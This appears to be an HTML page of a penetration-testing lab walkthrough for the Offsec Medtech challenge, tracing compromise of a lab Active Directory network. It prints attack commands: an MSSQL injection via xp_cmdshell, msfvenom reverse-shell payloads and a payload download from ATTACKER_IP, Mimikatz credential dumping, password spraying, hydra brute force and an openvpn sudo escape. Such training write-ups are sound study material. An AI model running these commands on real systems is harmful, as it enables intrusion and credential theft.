@@ -1,0 +1,397 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="description" content="Offensive security writeup — penetration testing lab walkthrough.">
+    <meta name="keywords" content="penetration testing, pentesting, OSCP, TryHackMe, cybersecurity, ethical hacking">
+    <meta name="author" content="Darkstar">
+    <meta name="robots" content="index, follow">
+    <title>Offsec - Medtech - Walkthrough — Darkstar</title>
+    <link rel="icon" href="/favicon.svg" type="image/svg+xml">
+
+    <script src="../../../assets/js/theme.js"></script>
+    <link rel="stylesheet" href="../../../assets/css/writeup.css">
+    <link rel="stylesheet" href="../../../assets/css/global.css">
+    <link rel="stylesheet" href="../../../assets/css/index.css">
+    <link rel="stylesheet" href="../../../assets/css/code.css">
+    <link rel="stylesheet" href="../../../assets/css/explain.css">
+
+    <script src="../../../assets/js/nav.js" defer></script>
+    <script src="../../../assets/js/footer.js" defer></script>
+    <script src="../../../assets/js/zoomer.js" defer></script>
+    <script src="../../../assets/js/writeup.js" defer></script>
+</head>
+<body>
+    <!-- Site header is injected by assets/js/nav.js -->
+    <main>
+        <article class="writeup">
+            <div class="lab-header">
+                <h1 class="lab-title">Offsec - Medtech - Walkthrough</h1>
+
+                <ul class="lab-meta">
+                    <li><strong>Date</strong> 2026-10-09</li>
+                    <li><strong>Platform</strong> Offsec</li>
+                    <li><strong>Difficulty</strong> Hard</li>
+                    <li><strong>Team</strong> <span class="team-badge red">Red Team</span></li>
+                    <li><strong>Link</strong> <a href="https://portal.offsec.com/machine/challenge-1-medtech-46865" target="_blank" rel="noopener noreferrer">Open Lab ↗</a></li>
+                    <li><strong>Tags</strong> <span class="tag">AD</span> <span class="tag">Windows</span> <span class="tag">Linux</span> <span class="tag">Pivoting</span></li>
+                </ul>
+            </div>
+
+            <section class="writeup-section">
+                <h2 class="section-title">summary</h2>
+
+                <p>Scanning the network reveals three hosts, one of which is a Windows server running a website that we use to get a reverse shell through SQL injection. Using the GodPotato exploit we manage to become NT AUTHORITY\SYSTEM. Running Mimikatz reveals the plaintext credentials of user Joe. We then pivot into the internal network through Ligolo-ng and discover that Joe is local admin on FILES02. FILES02 reveals a file containing four NTLM hashes, which we abuse to move laterally to CLIENT02, where Wario is local admin. We then spray Wario's password against a list of known users and find that yoshi reuses it, which we use to log in as local admin on CLIENT01. We also spray Wario's password over RDP and find that Wario is local admin on DEV04, where we escalate privileges by abusing a scheduled task that runs as NT AUTHORITY\SYSTEM. From DEV04 we run Mimikatz and extract the plaintext password of user Leon, which gives us full domain admin. Additionally, we find credentials on the DC which allow us to log in to 192.168.x.120 and become root. We then use Hydra to launch a dictionary attack against the same user found on .120 and recover the password. We land in a restricted shell, which we escape by abusing sudo. We then find an SSH private key and manage to log in as user Mario on 172.16.x.14, ultimately resulting in complete network takeover.</p>
+            </section>
+            <section class="writeup-section">
+                <h2 class="section-title">Enumeration</h2>
+
+                <p>Let's start with a full network scan:</p>
+                <div class="command-wrapper output-block">
+    <div class="output-label">sudo nmap -p- -T4 -A 192.168.104.120</div>
+    <pre><code data-copy-content="22/tcp open  ssh     OpenSSH 8.4p1 Debian 5+deb11u1 (protocol 2.0)&#10;| ssh-hostkey:&#10;|   3072 f9:ec:cd:c7:d2:3f:dd:29:41:10:52:73:40:7e:72:d6 (RSA)&#10;|   256 a6:19:4d:0e:94:d4:2a:43:f3:d5:ab:ae:a5:40:e9:c8 (ECDSA)&#10;|_  256 5b:dd:c6:3b:fb:cf:f3:1c:46:ff:9d:e2:41:4f:c4:c2 (ED25519)&#10;80/tcp open  http    WEBrick httpd 1.6.1 (Ruby 2.7.4 (2021-07-07))&#10;|_http-title: PAW! (PWK Awesome Website)&#10;|_http-server-header: WEBrick/1.6.1 (Ruby/2.7.4/2021-07-07)">22/tcp open  ssh     OpenSSH 8.4p1 Debian 5+deb11u1 (protocol 2.0)
+| ssh-hostkey:
+|   3072 f9:ec:cd:c7:d2:3f:dd:29:41:10:52:73:40:7e:72:d6 (RSA)
+|   256 a6:19:4d:0e:94:d4:2a:43:f3:d5:ab:ae:a5:40:e9:c8 (ECDSA)
+|_  256 5b:dd:c6:3b:fb:cf:f3:1c:46:ff:9d:e2:41:4f:c4:c2 (ED25519)
+80/tcp open  http    WEBrick httpd 1.6.1 (Ruby 2.7.4 (2021-07-07))
+|_http-title: PAW! (PWK Awesome Website)
+|_http-server-header: WEBrick/1.6.1 (Ruby/2.7.4/2021-07-07)</code></pre>
+</div>
+                <div class="command-wrapper output-block">
+    <div class="output-label">sudo nmap -p- -T4 -A 192.168.104.121</div>
+    <pre><code data-copy-content="80/tcp    open  http          Microsoft IIS httpd 10.0&#10;|_http-server-header: Microsoft-IIS/10.0&#10;|_http-title: MedTech&#10;| http-methods:&#10;|_  Potentially risky methods: TRACE&#10;135/tcp   open  msrpc         Microsoft Windows RPC&#10;139/tcp   open  netbios-ssn   Microsoft Windows netbios-ssn&#10;445/tcp   open  microsoft-ds?&#10;5985/tcp  open  http          Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)&#10;|_http-title: Not Found&#10;|_http-server-header: Microsoft-HTTPAPI/2.0&#10;5986/tcp  open  ssl/wsmans?&#10;| ssl-cert: Subject: commonName=Cloudbase-Init WinRM&#10;| tls-alpn:&#10;|   h2&#10;|_  http/1.1&#10;|_ssl-date: TLS randomness does not represent time&#10;47001/tcp open  http          Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)&#10;|_http-title: Not Found&#10;|_http-server-header: Microsoft-HTTPAPI/2.0&#10;49664-67/tcp open  msrpc         Microsoft Windows RPC&#10;49670/tcp open  msrpc         Microsoft Windows RPC&#10;49671/tcp open  msrpc         Microsoft Windows RPC&#10;49676/tcp open  msrpc         Microsoft Windows RPC&#10;49706/tcp open  msrpc         Microsoft Windows RPC">80/tcp    open  http          Microsoft IIS httpd 10.0
+|_http-server-header: Microsoft-IIS/10.0
+|_http-title: MedTech
+| http-methods:
+|_  Potentially risky methods: TRACE
+135/tcp   open  msrpc         Microsoft Windows RPC
+139/tcp   open  netbios-ssn   Microsoft Windows netbios-ssn
+445/tcp   open  microsoft-ds?
+5985/tcp  open  http          Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
+|_http-title: Not Found
+|_http-server-header: Microsoft-HTTPAPI/2.0
+5986/tcp  open  ssl/wsmans?
+| ssl-cert: Subject: commonName=Cloudbase-Init WinRM
+| tls-alpn:
+|   h2
+|_  http/1.1
+|_ssl-date: TLS randomness does not represent time
+47001/tcp open  http          Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
+|_http-title: Not Found
+|_http-server-header: Microsoft-HTTPAPI/2.0
+49664-67/tcp open  msrpc         Microsoft Windows RPC
+49670/tcp open  msrpc         Microsoft Windows RPC
+49671/tcp open  msrpc         Microsoft Windows RPC
+49676/tcp open  msrpc         Microsoft Windows RPC
+49706/tcp open  msrpc         Microsoft Windows RPC</code></pre>
+</div>
+                <div class="command-wrapper output-block">
+    <div class="output-label">sudo nmap -p- -T4 -A 192.168.104.122</div>
+    <pre><code data-copy-content="22/tcp   open  ssh      OpenSSH 8.9p1 Ubuntu 3 (Ubuntu Linux; protocol 2.0)&#10;| ssh-hostkey:&#10;|   256 98:1c:83:ee:75:46:51:c2:4f:37:5e:f6:d3:8d:b9:2d (ECDSA)&#10;|_  256 f4:46:5e:ca:4f:a7:3b:06:7d:76:a2:e0:82:54:38:33 (ED25519)&#10;1194/tcp open  openvpn?">22/tcp   open  ssh      OpenSSH 8.9p1 Ubuntu 3 (Ubuntu Linux; protocol 2.0)
+| ssh-hostkey:
+|   256 98:1c:83:ee:75:46:51:c2:4f:37:5e:f6:d3:8d:b9:2d (ECDSA)
+|_  256 f4:46:5e:ca:4f:a7:3b:06:7d:76:a2:e0:82:54:38:33 (ED25519)
+1194/tcp open  openvpn?</code></pre>
+</div>
+            </section>
+            <section class="writeup-section">
+                <h2 class="section-title">WEB02 - 192.168.x.121</h2>
+
+                <p>Heading to http://192.168.104.121/ reveals a login page on http://192.168.104.121/login.aspx. When we enter a ' as username, we get an SQL error:</p>
+                <img src="images/sqlerror.png" class="lab-image zoomable" alt="">
+                <p>The error points to MSSQL, I tried the following base64 encoded powershell reverse shell payload and started a netcat listener on port 4444:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="' EXECUTE xp_cmdshell 'powershell -e PAYLOAD_HERE'--">└─$ ' EXECUTE xp_cmdshell 'powershell -e PAYLOAD_HERE'--</code></pre>
+</div>
+                <p>It lands a shell as the mssql$sqlexpress user:</p>
+                <img src="images/weremsql.png" class="lab-image zoomable" alt="">
+                <p>I escalated privileges to NT AUTHORITY/SYSTEM by using the godpotato exploit which you can get <a href="https://github.com/BeichenDream/GodPotato" target="_blank">here</a>.</p>
+                <p>I executed the following command to check the user godpotato was running as:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content=".\GodPotato-NET4.exe -cmd &quot;cmd /c whoami&quot;">└─$ .\GodPotato-NET4.exe -cmd &quot;cmd /c whoami&quot;</code></pre>
+</div>
+                <img src="images/GodNT.png" class="lab-image zoomable" alt="">
+                <p>It runs as NT AUTHORITY/SYSTEM, so I started a netcat listener on port 5555 and executed the following command:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content=".\GodPotato-NET4.exe -cmd &quot;powershell -e BASE64_PAYLOAD&quot;">└─$ .\GodPotato-NET4.exe -cmd &quot;powershell -e BASE64_PAYLOAD&quot;</code></pre>
+</div>
+                <p>Resulting in a reverse shell on port 5555 as NT AUTHORITY/SYSTEM:</p>
+                <img src="images/NTon5555-1.png" class="lab-image zoomable" alt="">
+                <p>We can now read proof.txt located on <b>C:\Users\Administrator\Desktop\proof.txt</b>:</p>
+                <img src="images/web02proof.png" class="lab-image zoomable" alt="">
+                <p><br>
+<b>LATERAL MOVEMENT</b>
+<br>
+We run mimikatz to extract potentially cached user credentials, we transfer mimikatz to WEB02 and execute:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content=".\mimikatz.exe &quot;privilege::debug&quot; &quot;sekurlsa::logonpasswords&quot; &quot;exit&quot;">└─$ .\mimikatz.exe &quot;privilege::debug&quot; &quot;sekurlsa::logonpasswords&quot; &quot;exit&quot;</code></pre>
+</div>
+                <p>It reveals the password of user Joe:</p>
+                <img src="images/FoundJoe.png" class="lab-image zoomable" alt="">
+                <p>Now running <b>ipconfig</b> shows that this machine has access to an internal network:</p>
+                <img src="images/dmz.png" class="lab-image zoomable" alt="">
+                <p>In order to reach the subnet, we need to use ligolo-ng. That can be done by transfering the ligolo agent to WEB02 and execute the following on kali:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="sudo ip tuntap add user $USER mode tun ligolo">└─$ sudo ip tuntap add user $USER mode tun ligolo</code></pre>
+</div>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="sudo ip link set ligolo up">└─$ sudo ip link set ligolo up</code></pre>
+</div>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="sudo ligolo-proxy -selfcert">└─$ sudo ligolo-proxy -selfcert</code></pre>
+</div>
+                <p>Then connect the agent to our proxy, so on WEB02:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content=".\agent.exe -connect KALI_IP:11601 -ignore-cert">└─$ .\agent.exe -connect KALI_IP:11601 -ignore-cert</code></pre>
+</div>
+                <p>Then on kali, select the session by entering session in the ligolo-ng shell:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="session">└─$ session</code></pre>
+</div>
+                <p>And then:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="start --tun ligolo">└─$ start --tun ligolo</code></pre>
+</div>
+                <p>Now in a new terminal:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="sudo ip route add 172.16.x.0/24 dev ligolo">└─$ sudo ip route add 172.16.x.0/24 dev ligolo</code></pre>
+</div>
+                <p>The tunnel is now set up as we can reach the 172 subnet.</p>
+            </section>
+            <section class="writeup-section">
+                <h2 class="section-title">FILES02 - 172.16.x.11</h2>
+
+                <p>I sprayed the credentials of Joe over SMB and found that Joe is local admin on FILES02:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="nxc smb 172.16.x.0/24 -u joe -p 'PASSWORD_HERE'">└─$ nxc smb 172.16.x.0/24 -u joe -p 'PASSWORD_HERE'</code></pre>
+</div>
+                <img src="images/joeisAdminOn02-1.png" class="lab-image zoomable" alt="">
+                <p>I logged in over WinRM as Joe on FILES02 and got local.txt:</p>
+                <img src="images/Files02local.png" class="lab-image zoomable" alt="">
+                <p>And since joe is admin, I was able to read proof.txt:</p>
+                <img src="images/files02proof.png" class="lab-image zoomable" alt="">
+                <p>Checking Joe's folders reveals <b>C:\Users\joe\Documents\fileMonitorBackup.log</b> which contains 4 NTLM hashes of the following users:
+<ul>
+<li>daisy</li>
+<li>toad</li>
+<li>wario</li>
+<li>goomba</li>
+</ul>
+I tried cracking the hashes with hashcat:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="hashcat -m 1000 hash.txt rockyou.txt">└─$ hashcat -m 1000 hash.txt rockyou.txt</code></pre>
+</div>
+                <img src="images/crackedWario.png" class="lab-image zoomable" alt="">
+                <p>It recovered only Wario's password.</p>
+            </section>
+            <section class="writeup-section">
+                <h2 class="section-title">CLIENT02 - 172.16.x.83</h2>
+
+                <p>I sprayed Wario's recovered password over WinRM with nxc: </p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="nxc winrm 172.16.x.0/24 -u wario -p 'PASSWORD'">└─$ nxc winrm 172.16.x.0/24 -u wario -p 'PASSWORD'</code></pre>
+</div>
+                <p>This revealed that Wario is local admin on CLIENT02:</p>
+                <img src="images/localadminonclient02-1.png" class="lab-image zoomable" alt="">
+                <p>I logged in over WinRM:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="evil-winrm -i CLIENT02.medtech.com -u wario -p 'PASSWORD_HERE'">└─$ evil-winrm -i CLIENT02.medtech.com -u wario -p 'PASSWORD_HERE'</code></pre>
+</div>
+                <p>It landed a shell, however, I wasn't admin. In fact, I was a normal user. I was able to read local.txt though:</p>
+                <img src="images/CLIENT02local.png" class="lab-image zoomable" alt="">
+                <p><b>Privilege Escalation</b></p>
+                <p>I found a binary called "auditTracker.exe": <b>C:\DevelopmentExecutables\auditTracker.exe</b>. sc shows that this binary is a service executed as localSystem:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="sc.exe qc auditTracker">└─$ sc.exe qc auditTracker</code></pre>
+</div>
+                <p>Icacls shows that I have full write access over the binary:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="icacls C:\DevelopmentExecutables\auditTracker.exe">└─$ icacls C:\DevelopmentExecutables\auditTracker.exe</code></pre>
+</div>
+                <img src="images/pastedfile.png" class="lab-image zoomable" alt="">
+                <p>I create a reverse shell payload with msfvenom:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="msfvenom -p windows/x64/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=7777 -f exe -o auditTracker.exe">└─$ msfvenom -p windows/x64/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=7777 -f exe -o auditTracker.exe</code></pre>
+</div>
+                <p>Started Metasploit and executed the following commands:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="use multi/handler">└─$ use multi/handler</code></pre>
+</div>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="set LHOST tun0">└─$ set LHOST tun0</code></pre>
+</div>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="set LPORT 7777">└─$ set LPORT 7777</code></pre>
+</div>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="set PAYLOAD windows/x64/shell_reverse_tcp">└─$ set PAYLOAD windows/x64/shell_reverse_tcp</code></pre>
+</div>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="run">└─$ run</code></pre>
+</div>
+                <p>Inside Evil-WinRM we have to make a backup of the current binary:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="Move-Item C:\DevelopmentExecutables\auditTracker.exe C:\DevelopmentExecutables\auditTracker.exe.bak">└─$ Move-Item C:\DevelopmentExecutables\auditTracker.exe C:\DevelopmentExecutables\auditTracker.exe.bak</code></pre>
+</div>
+                <p>Then upload the reverse shell payload to <b>C:\DevelopmentExecutables</b>, in Evil-WinRM:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="upload /path/to/auditTracker.exe">└─$ upload /path/to/auditTracker.exe</code></pre>
+</div>
+                <p>Then start the service:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="sc.exe start auditTracker">└─$ sc.exe start auditTracker</code></pre>
+</div>
+                <p>This landed a reverse shell as NT AUTHORITY/SYSTEM:</p>
+                <img src="images/ddawdawdawdawdwa-1.png" class="lab-image zoomable" alt="">
+                <p>Proof.txt is located at <b>C:\Users\Administrator\Desktop\proof.txt</b>:</p>
+                <img src="images/adminProofCLIENT02.png" class="lab-image zoomable" alt="">
+            </section>
+            <section class="writeup-section">
+                <h2 class="section-title">CLIENT01 - 172.16.x.82 </h2>
+
+                <p>I ran bloodhound which returned all users on the network, then I sprayed Wario's password to all users:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="nxc smb 172.16.168.0/24 -u users.txt -p 'WARIO_PASSWORD'">└─$ nxc smb 172.16.168.0/24 -u users.txt -p 'WARIO_PASSWORD'</code></pre>
+</div>
+                <img src="images/YoshiIsAdminOnCLIENT01-1.png" class="lab-image zoomable" alt="">
+                <p>Turns out Yoshi is local admin on CLIENT01.
+I logged in over WinRM:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="evil-winrm -i CLIENT01.medtech.com -u yoshi -p 'WARIO_PASSWORD'">└─$ evil-winrm -i CLIENT01.medtech.com -u yoshi -p 'WARIO_PASSWORD'</code></pre>
+</div>
+                <p>It indeed spawned a shell as local admin. I was able to read proof.txt on C:\Users\Administrator\Desktop:</p>
+                <img src="images/ProofClient01.png" class="lab-image zoomable" alt="">
+                <p>There was no local.txt on the system.</p>
+            </section>
+            <section class="writeup-section">
+                <h2 class="section-title">DEV04 - 172.16.x.12 </h2>
+
+                <p>I sprayed the Wario's and Yoshi's password, but now over RDP:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="nxc rdp 172.16.154.0/24 -u users.txt -p 'WARIO_PASSWORD' --continue-on-success">└─$ nxc rdp 172.16.154.0/24 -u users.txt -p 'WARIO_PASSWORD' --continue-on-success</code></pre>
+</div>
+                <p>And it turns out that Yoshi is also local admin on DEV04:</p>
+                <img src="images/YoshiOnDEV04-1.png" class="lab-image zoomable" alt="">
+                <p>Log in over RDP:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="xfreerdp /v:DEV04.medtech.com /u:yoshi /p:'YOSHI_PASSWORD''">└─$ xfreerdp /v:DEV04.medtech.com /u:yoshi /p:'YOSHI_PASSWORD''</code></pre>
+</div>
+                <p>Upon login I see that yoshi is no a local admin. So I have to find a way to escalate my privileges. But first, local.txt:</p>
+                <img src="images/localOnDEV.png" class="lab-image zoomable" alt="">
+                <p><b>Privilege Escalation</b></p>
+                <p>I find a binary called "backup.exe" in <b>C:\TEMP</b>. icacls shows that I have modify rights over the binary: 
+
+</p>
+                <img src="images/backup.exe.png" class="lab-image zoomable" alt="">
+                <p>I generated a meterpreter payload:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="msfvenom -p windows/meterpreter/reverse_tcp LHOST=ATTACKER_IP LPORT=5555 -f exe -o backup.exe">└─$ msfvenom -p windows/meterpreter/reverse_tcp LHOST=ATTACKER_IP LPORT=5555 -f exe -o backup.exe</code></pre>
+</div>
+                <p>I made backup of "C:\TEMP\backup.exe" and then changed directory:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="cd C:\TEMP">└─$ cd C:\TEMP</code></pre>
+</div>
+                <p>On kali I started a web server and transferred backup.exe to C:\TEMP:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="iwr -uri http://ATTACKER_IP/backup.exe -Outfile backup.exe">└─$ iwr -uri http://ATTACKER_IP/backup.exe -Outfile backup.exe</code></pre>
+</div>
+                <p>Started the Metasploit listener. After a few seconds a connection was opened:</p>
+                <img src="images/DEV04Pwned-1.png" class="lab-image zoomable" alt="">
+                <p>proof.txt is located on <b>C:\Users\Administrator\Desktop</b>:</p>
+                <img src="images/proofOfDEV04.png" class="lab-image zoomable" alt="">
+                <p>I then transferred mimikatz to the machine and extracted the password of leon from memory:</p>
+                <img src="images/leonPasswordOnDEV04.png" class="lab-image zoomable" alt="">
+            </section>
+            <section class="writeup-section">
+                <h2 class="section-title">PROD01 - 172.16.x.13 </h2>
+
+                <p>Leon is domain admin, we can for a fact log into every single domain joined machine and be admin. PROD01 is no exception:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="evil-winrm -i PROD01.medtech.com -u leon -p 'LEON_PASSWORD'">└─$ evil-winrm -i PROD01.medtech.com -u leon -p 'LEON_PASSWORD'</code></pre>
+</div>
+                <p>I was able to read C:\Users\Administrator\proof.txt:</p>
+                <img src="images/PROD01proof.png" class="lab-image zoomable" alt="">
+            </section>
+            <section class="writeup-section">
+                <h2 class="section-title">DC01 - 172.16.x.10</h2>
+
+                <p>Since Leon is a domain admin, I was able to log in over WinRM to the DC:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="evil-winrm -i DC01.medtech.com -u leon -p 'LEON_PASSWORD'">└─$ evil-winrm -i DC01.medtech.com -u leon -p 'LEON_PASSWORD'</code></pre>
+</div>
+                <p>It landed an elevated shell. proof.txt is located on <b>C:\Users\Administrator\Desktop\proof.txt</b>:</p>
+                <img src="images/DC01proof.png" class="lab-image zoomable" alt="">
+                <p>I also found a file called Credentials.txt on the Administrator's desktop. It contains the credentials for user offsec to log in to WEB01 (192.168.x.120):</p>
+                <img src="images/offsecCredsWEB01.png" class="lab-image zoomable" alt="">
+            </section>
+            <section class="writeup-section">
+                <h2 class="section-title">WEB01 - 192.168.x.120</h2>
+
+                <p>So, with the credentials I found on the DC, I logged into WEB01 over ssh:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="ssh offsec@web01.medtech.com">└─$ ssh offsec@web01.medtech.com</code></pre>
+</div>
+                <p>Executing "history" reveals a set of commands, executed during an earlier session:</p>
+                <img src="images/history.png" class="lab-image zoomable" alt="">
+                <p>I executed "<b>su root</b>":</p>
+                <img src="images/RootAlreadyQuestionmark.png" class="lab-image zoomable" alt="">
+                <p>It made me root instantly. I was thus able to read proof.txt:</p>
+                <img src="images/WEB01proo.png" class="lab-image zoomable" alt="">
+            </section>
+            <section class="writeup-section">
+                <h2 class="section-title">192.168.x.122</h2>
+
+                <p>I tried a dictionary attack on user offsec,on .122 using hydra:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="hydra -l 'offsec' -P /usr/share/seclists/Passwords/Common-Credentials/xato-net-10-million-passwords-1000.txt ssh://192.168.x.122">└─$ hydra -l 'offsec' -P /usr/share/seclists/Passwords/Common-Credentials/xato-net-10-million-passwords-1000.txt ssh://192.168.x.122</code></pre>
+</div>
+                <img src="images/foundPassword-1.png" class="lab-image zoomable" alt="">
+                <p>I logged in over ssh but landed in an lshell, which stands for "LimitedShell".</p>
+                <img src="images/lshell-1.png" class="lab-image zoomable" alt="">
+                <p>I had to somehow escape it. I searched the internet for clues and found out I could enter "?" to get help, just "help" would've worked as well:</p>
+                <img src="images/whatcanwerun.png" class="lab-image zoomable" alt="">
+                <p>It states that I can run sudo. As seen in the nmap scan, openvpn is present on this system. so I checked <a target="_blank" href="https://gtfobins.github.io/">GTFObins</a> for a way to abuse openvpn:</p>
+                <img src="images/GTFO.png" class="lab-image zoomable" alt="">
+                <p>I executed the following command:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="sudo openvpn --dev null --script-security 2 --up '/bin/sh -s'">└─$ sudo openvpn --dev null --script-security 2 --up '/bin/sh -s'</code></pre>
+</div>
+                <p>And it handed me a root shell immediately:</p>
+                <img src="images/rootYesOn120-1.png" class="lab-image zoomable" alt="">
+                <p>I was able to read both local.txt and proof.txt:</p>
+                <img src="images/local120.png" class="lab-image zoomable" alt="">
+                <img src="images/proof120.png" class="lab-image zoomable" alt="">
+                <p>I then searched for ssh private keys I may had read access to:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="find / -name 'id_rsa*' -o -name 'authorized_keys' 2&gt;/dev/null">└─$ find / -name 'id_rsa*' -o -name 'authorized_keys' 2&gt;/dev/null</code></pre>
+</div>
+                <img src="images/itsamemario.png" class="lab-image zoomable" alt="">
+                <p>I could read the private key of Mario which is transferred to my kali machine.</p>
+            </section>
+            <section class="writeup-section">
+                <h2 class="section-title">172.16.x.14</h2>
+
+                <p>I used the previously found private key of Mario to log in over SSH on 172.16.x.14:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="ssh -i id_rsa mario@172.16.x.14">└─$ ssh -i id_rsa mario@172.16.x.14</code></pre>
+</div>
+                <p>Landing in the shell as expected as user Mario, I grabbed local.txt:</p>
+                <img src="images/MarioYoureALocalNow.png" class="lab-image zoomable" alt="">
+                <p>That was the last flag.</p>
+            </section>
+            <section class="writeup-section">
+                <h2 class="section-title">Conclusion</h2>
+
+                <p>You may have noticed a few changes in the third octat of the target ip's. Mind me, I didn't do this in one session. I actually did in 6 session if I remember correctly. Anyway, this was it, I hope you learned something new.
+Have a nice rest of your day.</p>
+            </section>
+        </article>
+    </main>
+
+    <footer>
+        Copyleft &copy; <span id="year"></span> &nbsp;·&nbsp; Darkstar
+    </footer>
+</body>
+</html>
